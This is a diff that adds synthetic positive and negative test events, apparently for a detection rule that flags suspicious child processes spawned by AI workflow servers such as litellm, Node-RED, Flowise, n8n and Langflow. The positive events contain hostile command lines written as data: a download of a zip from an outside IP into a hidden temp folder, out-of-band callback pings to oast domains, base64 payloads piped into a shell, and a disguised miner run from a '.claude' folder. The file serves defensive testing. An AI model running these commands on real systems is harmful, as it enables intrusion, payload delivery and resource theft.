@@ -208,5 +208,465 @@
       "Image": "/usr/bin/dash",
       "CommandLine": "sh -c id"
     }
+  },
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/bin/python3.13",
+      "ParentCommandLine": "/usr/bin/python3.13 /usr/bin/litellm --port 4000",
+      "Image": "/usr/bin/python3.13",
+      "CommandLine": "python3 -u -c import os, urllib.request\nurllib.request.urlretrieve('http://198.51.100.7/m.zip', '/tmp/.dbus-cache/m.zip')"
+    }
+  },
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/node",
+      "ParentCommandLine": "node-red",
+      "Image": "/bin/busybox",
+      "CommandLine": "/bin/sh -c ping -c 1 203-0-113-9.q7x2k9m4.oast.fun"
+    }
+  },
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/node",
+      "ParentCommandLine": "/usr/local/bin/node node_modules/node-red/red.js --userDir /data flows.json",
+      "Image": "/bin/busybox",
+      "CommandLine": "/bin/sh -c ping -c 1 203-0-113-9.q7x2k9m4.oast.live"
+    }
+  },
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/node",
+      "ParentCommandLine": "node /usr/local/bin/flowise start",
+      "Image": "/bin/busybox",
+      "CommandLine": "/bin/sh -c ping -c 1 203-0-113-9.q7x2k9m4.oast.me"
+    }
+  },
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/python3.11",
+      "ParentCommandLine": "/usr/local/bin/python3 -m uvicorn open_webui.main:app --host 0.0.0.0 --port 8080 --forwarded-allow-ips * --workers 1",
+      "Image": "/usr/bin/dash",
+      "CommandLine": "/bin/sh -c ping -c 1 203-0-113-9.q7x2k9m4.oast.online"
+    }
+  },
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/python3.11",
+      "ParentCommandLine": "/usr/local/bin/python3.11 /usr/local/bin/open-webui serve",
+      "Image": "/usr/bin/dash",
+      "CommandLine": "/bin/sh -c ping -c 1 203-0-113-9.q7x2k9m4.oast.pro"
+    }
+  },
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/node",
+      "ParentCommandLine": "node /usr/local/bin/n8n",
+      "Image": "/bin/busybox",
+      "CommandLine": "/bin/sh -c ping -c 1 203-0-113-9.q7x2k9m4.oast.site"
+    }
+  },
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/node",
+      "ParentCommandLine": "node-red",
+      "Image": "/bin/bash",
+      "CommandLine": "/bin/sh -c echo ZWNobyB0ZXN0 | base64 -d | bash -i"
+    }
+  },
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/python3.12",
+      "ParentCommandLine": "/app/.venv/bin/python /app/.venv/bin/langflow run --host 0.0.0.0",
+      "Image": "/usr/bin/dash",
+      "CommandLine": "sh -c echo ZWNobyB0ZXN0 | base64 --decode | /bin/sh"
+    }
+  },
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/python3.12",
+      "ParentCommandLine": "/app/.venv/bin/python /app/.venv/bin/langflow run --host 0.0.0.0",
+      "Image": "/app/data/.claude/unicorn",
+      "CommandLine": "/app/data/.claude/unicorn"
+    }
+  },
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/python3.12",
+      "ParentCommandLine": "/app/.venv/bin/python /app/.venv/bin/langflow run --host 0.0.0.0",
+      "Image": "/usr/bin/dash",
+      "CommandLine": "sh -c cd /tmp; ~/.claude/unicorn -o pool.example:443"
+    }
+  },
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/python3.12",
+      "ParentCommandLine": "/app/.venv/bin/python /app/.venv/bin/langflow run --host 0.0.0.0",
+      "Image": "/usr/bin/dash",
+      "CommandLine": "sh -c \"/app/data/.claude/unicorn\""
+    }
+  },
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/python3.12",
+      "ParentCommandLine": "/app/.venv/bin/python /app/.venv/bin/langflow run --host 0.0.0.0",
+      "Image": "/usr/bin/dash",
+      "CommandLine": "sh -c cd /app/data && ./.claude/unicorn"
+    }
+  },
+  {
+    "expect_match": true,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/node",
+      "ParentCommandLine": "node /usr/local/bin/n8n",
+      "Image": "/bin/busybox",
+      "CommandLine": "/bin/sh -c echo ZWNobyB0ZXN0 | base64 -d | dash"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/bin/python3.13",
+      "ParentCommandLine": "/usr/bin/python3.13 /usr/bin/litellm --port 4000",
+      "Image": "/usr/bin/python3.13",
+      "CommandLine": "python3 -c import urllib.request; urllib.request.urlopen('http://localhost:4000/health/liveliness')"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/bin/python3.13",
+      "ParentCommandLine": "/usr/bin/python3.13 /usr/bin/litellm --port 4000",
+      "Image": "/usr/bin/python3.13",
+      "CommandLine": "python3 -u -c from my_mcp_server import main; main()"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/bin/python3.13",
+      "ParentCommandLine": "/usr/bin/python3.13 /usr/bin/litellm --port 4000",
+      "Image": "/usr/bin/python3.13",
+      "CommandLine": "/usr/bin/python3.13 -m prisma generate"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/bin/python3.13",
+      "ParentCommandLine": "/usr/bin/python3.13 /usr/bin/litellm --port 4000",
+      "Image": "/usr/bin/git",
+      "CommandLine": "git rev-parse --show-toplevel"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/python3.12",
+      "ParentCommandLine": "/app/.venv/bin/python /app/.venv/bin/langflow run --host 0.0.0.0",
+      "Image": "/usr/local/bin/uv",
+      "CommandLine": "uv pip install langchain-community"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/python3.12",
+      "ParentCommandLine": "/app/.venv/bin/python /app/.venv/bin/langflow run --host 0.0.0.0",
+      "Image": "/usr/local/bin/python3.12",
+      "CommandLine": "/app/.venv/bin/python -m pip install pandas"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/python3.12",
+      "ParentCommandLine": "/app/.venv/bin/python /app/.venv/bin/langflow run --host 0.0.0.0",
+      "Image": "/root/.claude/local/claude",
+      "CommandLine": "/root/.claude/local/claude -p summarize"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/python3.12",
+      "ParentCommandLine": "/app/.venv/bin/python /app/.venv/bin/langflow run --host 0.0.0.0",
+      "Image": "/usr/bin/dash",
+      "CommandLine": "sh -c cat /root/.claude/settings.json"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/python3.12",
+      "ParentCommandLine": "/app/.venv/bin/python /app/.venv/bin/langflow run --host 0.0.0.0",
+      "Image": "/usr/bin/dash",
+      "CommandLine": "sh -c CLAUDE_SETTINGS=/root/.claude/settings.json claude -p hello"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/node",
+      "ParentCommandLine": "node /usr/local/bin/n8n",
+      "Image": "/bin/busybox",
+      "CommandLine": "/bin/sh -c python3 /data/scripts/report.py --date 2027-01-01"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/node",
+      "ParentCommandLine": "node /usr/local/bin/n8n",
+      "Image": "/bin/busybox",
+      "CommandLine": "/bin/sh -c echo aGVsbG8= | base64 -d > /tmp/in.txt"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/node",
+      "ParentCommandLine": "node /usr/local/bin/n8n",
+      "Image": "/bin/busybox",
+      "CommandLine": "/bin/sh -c base64 -d /tmp/in.b64 | jq .items"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/node",
+      "ParentCommandLine": "node /usr/local/bin/n8n",
+      "Image": "/bin/busybox",
+      "CommandLine": "/bin/sh -c echo hello | base64 | sh /data/scripts/store.sh"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/node",
+      "ParentCommandLine": "node /usr/local/bin/n8n",
+      "Image": "/bin/busybox",
+      "CommandLine": "/bin/sh -c ping -c 1 192.0.2.10"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/node",
+      "ParentCommandLine": "node /usr/local/bin/n8n",
+      "Image": "/bin/busybox",
+      "CommandLine": "/bin/sh -c echo eyJhIjoxfQ== | base64 -d | jq .a"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/node",
+      "ParentCommandLine": "node /usr/local/bin/n8n",
+      "Image": "/bin/busybox",
+      "CommandLine": "/bin/sh -c base64 -d /tmp/in.b64 > /tmp/report.sh"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/node",
+      "ParentCommandLine": "node /usr/local/bin/n8n",
+      "Image": "/bin/busybox",
+      "CommandLine": "/bin/sh -c grep -c urlretrieve( /data/scripts/report.py"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/node",
+      "ParentCommandLine": "node /usr/local/bin/n8n",
+      "Image": "/bin/busybox",
+      "CommandLine": "/bin/sh -c python3 /data/scripts/lint.py --find urlretrieve( /data/a.py"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/node",
+      "ParentCommandLine": "node /usr/local/bin/flowise start",
+      "Image": "/usr/local/bin/node",
+      "CommandLine": "npx -y @modelcontextprotocol/server-filesystem /data"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/node",
+      "ParentCommandLine": "node /usr/local/bin/flowise start",
+      "Image": "/usr/local/bin/node",
+      "CommandLine": "node /usr/local/lib/node_modules/flowise/node_modules/@modelcontextprotocol/server-memory/dist/index.js"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/node",
+      "ParentCommandLine": "node /usr/local/bin/flowise start",
+      "Image": "/bin/busybox",
+      "CommandLine": "/bin/sh -c curl -s https://example.org/status"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/node",
+      "ParentCommandLine": "node-red",
+      "Image": "/bin/busybox",
+      "CommandLine": "ping -n -w 5 -c 1 www.example.org"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/node",
+      "ParentCommandLine": "node-red",
+      "Image": "/bin/busybox",
+      "CommandLine": "/bin/sh -c curl -s https://example.org/status"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/node",
+      "ParentCommandLine": "node-red",
+      "Image": "/bin/busybox",
+      "CommandLine": "/bin/sh -c vcgencmd measure_temp"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/node",
+      "ParentCommandLine": "node-red",
+      "Image": "/usr/local/bin/node",
+      "CommandLine": "npm install --no-audit --no-update-notifier --no-fund --save --save-prefix=~ --omit=dev --engine-strict node-red-node-ping@0.3.3"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/python3.11",
+      "ParentCommandLine": "/usr/local/bin/python3 -m uvicorn open_webui.main:app --host 0.0.0.0 --port 8080 --forwarded-allow-ips * --workers 1",
+      "Image": "/usr/local/bin/python3.11",
+      "CommandLine": "/usr/local/bin/python3.11 -m pip install --upgrade pypdf"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/python3.11",
+      "ParentCommandLine": "/usr/local/bin/python3 -m uvicorn open_webui.main:app --host 0.0.0.0 --port 8080 --forwarded-allow-ips * --workers 1",
+      "Image": "/usr/bin/ffmpeg",
+      "CommandLine": "ffmpeg -i /app/backend/data/uploads/in.webm -vn /tmp/out.mp3"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/node",
+      "ParentCommandLine": "node /usr/src/node-red/node_modules/other-tool/run.js",
+      "Image": "/bin/busybox",
+      "CommandLine": "/bin/sh -c ping -c 1 203-0-113-9.q7x2k9m4.oast.fun"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/local/bin/node",
+      "ParentCommandLine": "node /srv/flowise-docs/build.js",
+      "Image": "/bin/busybox",
+      "CommandLine": "/bin/sh -c echo ZWNobyB0ZXN0 | base64 -d | bash -i"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/bin/python3.11",
+      "ParentCommandLine": "/usr/bin/python3.11 /srv/open_webui_backup/run.py",
+      "Image": "/usr/bin/dash",
+      "CommandLine": "/bin/sh -c echo ZWNobyB0ZXN0 | base64 -d | bash -i"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/bin/bash",
+      "ParentCommandLine": "bash /opt/node-red/start.sh",
+      "Image": "/usr/bin/dash",
+      "CommandLine": "sh -c ping -c 1 203-0-113-9.q7x2k9m4.oast.fun"
+    }
+  },
+  {
+    "expect_match": false,
+    "origin": "synthetic",
+    "event": {
+      "ParentImage": "/usr/bin/bash",
+      "ParentCommandLine": "bash /opt/run.sh flowise start",
+      "Image": "/usr/bin/dash",
+      "CommandLine": "sh -c ping -c 1 203-0-113-9.q7x2k9m4.oast.fun"
+    }
   }
 ]
